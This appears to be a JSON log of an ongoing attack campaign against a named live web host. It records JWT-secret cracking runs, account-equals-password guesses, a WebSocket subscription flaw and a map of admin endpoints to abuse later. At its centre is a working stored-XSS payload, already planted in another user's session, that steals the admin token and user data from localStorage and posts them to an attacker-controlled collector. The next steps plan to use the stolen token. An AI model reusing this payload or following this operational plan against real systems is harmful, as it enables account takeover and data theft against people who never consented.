@@ -1,0 +1,83 @@
+{
+  "phase": "6-bbr",
+  "target": "yjkftzczczc.yjkft.bbroot.com",
+  "host": "206.187.201.175",
+  "ts_utc": "2026-12-17T10:56Z",
+  "egress": {"proxy": "http://127.0.0.1:7897", "exit_ip": "168.144.131.3", "local_ip_used": false},
+  "baseline_account": {"account": "@xk5520", "role": "user", "deviceId": 105, "token_file": "token_xk5520_p6.txt"},
+  "jwt_offline_crack": {
+    "alg": "HS256", "iss": "YujiWeb", "found": false,
+    "rounds": [
+      {"script": "crack_jwt.py", "source": "rockyou full (14,344,390 lines)", "candidates": 14344390, "elapsed_sec": 30.36, "rate_per_sec": 472542},
+      {"script": "crack_jwt2.py", "source": "jwt.secrets.list(103979) + app dict + rockyou top1M x12 rules", "candidates": 12107919, "elapsed_sec": 19.02, "rate_per_sec": 636700},
+      {"script": "crack_jwt3.py", "source": "rockyou full x5 rules + numeric masks 6/7/8 digits", "candidates": 182721950, "elapsed_sec": 253.98, "rate_per_sec": 719427}
+    ],
+    "total_candidates": 209174259,
+    "result": "no hit"
+  },
+  "stored_xss": {
+    "finding": "BBR-10 (high): unauthenticated stored XSS in agent console session-list preview -> admin token theft",
+    "sink": "bbr_main.js ChatPage render: span{innerHTML: formatPreviewMessage(o.lastMessage)} @248778; formatPreviewMessage does not escape HTML (only [图片:..]/[表情:..]/emoji text replacements; >30 chars kept if contains '<img')",
+    "v_html_literal_count": 0,
+    "innerhtml_count": 80,
+    "write_primitive": "anonymous POST /api/chat/send {sessionId:<customerName>_<agentAccount>, agentAccount, speakerType:1, content, customerName} creates/updates session bound to arbitrary agentAccount; lastMessage stored verbatim",
+    "write_verified": {"session": "pz2026_wbtestx1_@xk5520", "session_id": 2903, "lastMessage": "<b>wbtest</b>_1797504134", "anon_messages_readable": true},
+    "planted_payload": {
+      "target_session": "pz2026_wbxskft_kftzc", "agentAccount": "kftzc", "message_id": 32466,
+      "collector_session": "pz2026_wbxscol_@xk5520",
+      "payload_len": 374,
+      "payload": "<img src=x onerror=\"this.onerror=null;try{var t=String(localStorage.getItem('token'));var u=String(localStorage.getItem('user'));fetch('/api/chat/send',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({sessionId:'pz2026_wbxscol_@xk5520',agentAccount:'@xk5520',speakerType:1,customerName:'pz2026_wbxscol',content:'TK#'+t+'#U#'+u})})}catch(e){}\">"
+    },
+    "trigger": "kftzc opens/refreshes /yuji-console/chat -> loadSessions(agentAccount=kftzc) -> innerHTML -> fetch exfil to collector session",
+    "status": "planted; kftzc isOnline=false at 10:56Z; collector still 1 msg; background monitor_collector.py running",
+    "other_sinks_checked": {"formatContent": "safe (Ta escape + h8)", "sanitizeRichText": "DOMPurify", "visit_records": "escaped via h()", "caiji_title": "not rendered via innerHTML"}
+  },
+  "websocket": {
+    "endpoint": "wss://yjkftzczczc.yjkft.bbroot.com/ws/chat",
+    "agent_without_token": "error 认证失败，请重新登录; close 4001",
+    "agent_with_user_token_and_other_agentAccount": "connection accepted; subscribe 'global' ok but events bound to token account (no cross-account global leak)",
+    "session_subscribe_idor": {
+      "finding": "WS-01 (medium): subscribe(sessionId) has no ownership check",
+      "evidence": "token @xk5520 subscribed pz2026_wbxsws_kftzc -> received newMessage (ws_probe3.json); anonymous ?sessionId= mode also subscribes arbitrary key (ws_probe2.json)"
+    }
+  },
+  "prototype_pollution": {
+    "result": "negative",
+    "json_probes": 11, "query_probes": 3,
+    "marker": "wbpp", "marker_echoed": false,
+    "auth_state_changed": false,
+    "evidence": ["proto_results2.json", "REPORT_bbr_p6.md#4"]
+  },
+  "account_equals_password": {
+    "attempts": [
+      {"account": "@xk5520", "result": "success role=user (known, not admin)", "device": 105},
+      {"account": "jitaimei", "result": "code 2 账号或密码错误", "note": "trade username from pangxie/detail/1, 1 try"},
+      {"account": "kftzc", "result": "skipped (already tried in phase3, failed)"}
+    ]
+  },
+  "admin_bypass_negative": {
+    "path_variants": "403/404",
+    "header_variants": "403",
+    "alg_none_jwt": "401"
+  },
+  "admin_q06_map_pending_token": [
+    {"capability": "file_write", "endpoint": "POST /api/admin/upload", "notes": "FormData file; returns filename/path; check html/svg/js + /api/files headers"},
+    {"capability": "settings_egress", "endpoint": "POST /api/settings, POST /api/admin/test-oss, /api/admin/domains, /api/domain/bind, /api/channel/add", "notes": "OSS keys / domain bind"},
+    {"capability": "user_management", "endpoint": "/api/admin/users, POST /api/auth/admin-login-user {userId}", "notes": "impersonation token"},
+    {"capability": "announcement", "endpoint": "/api/announcement", "notes": "DOMPurify sanitizeRichText"},
+    {"capability": "caiji_egress", "endpoint": "/api/caiji/xianyu, /api/caiji/jiaoyiyou, /api/order/upload-remote-image", "notes": "external URL fetch only"},
+    {"capability": "links_cardkeys", "endpoint": "/api/admin/api-links/batch, /api/cardkey/generate, /api/registerkey/generate, /api/user/api-links/purchase", "notes": "business writes"},
+    {"capability": "backup_import", "endpoint": "not found in bundle (backup/restore literal 0)", "notes": "enumerate after admin"}
+  ],
+  "side_effects": {
+    "sessions_on_own_account": ["pz2026_wbtestx1_@xk5520 (id 2903, probe messages)", "pz2026_wbxscol_@xk5520 (COL_INIT)"],
+    "sessions_on_kftzc": ["pz2026_wbxskft_kftzc (payload msg 32466)", "pz2026_wbxsws_kftzc (WS_PING_BENIGN, WS_PING_2)"],
+    "visit_record_id": 8177, "push_subscription_id": 34, "chat_page_config_saved": "@xk5520 pageType=xy",
+    "logins": 2, "rate_limit_remaining": "18/20"
+  },
+  "next_steps": [
+    "watch collector_hit.json for kftzc token -> validate admin endpoints read-only first",
+    "if no trigger, payload persists until kftzc opens /yuji-console/chat",
+    "WS-01 + anonymous messages read can be used with leaked sessionKeys"
+  ]
+}
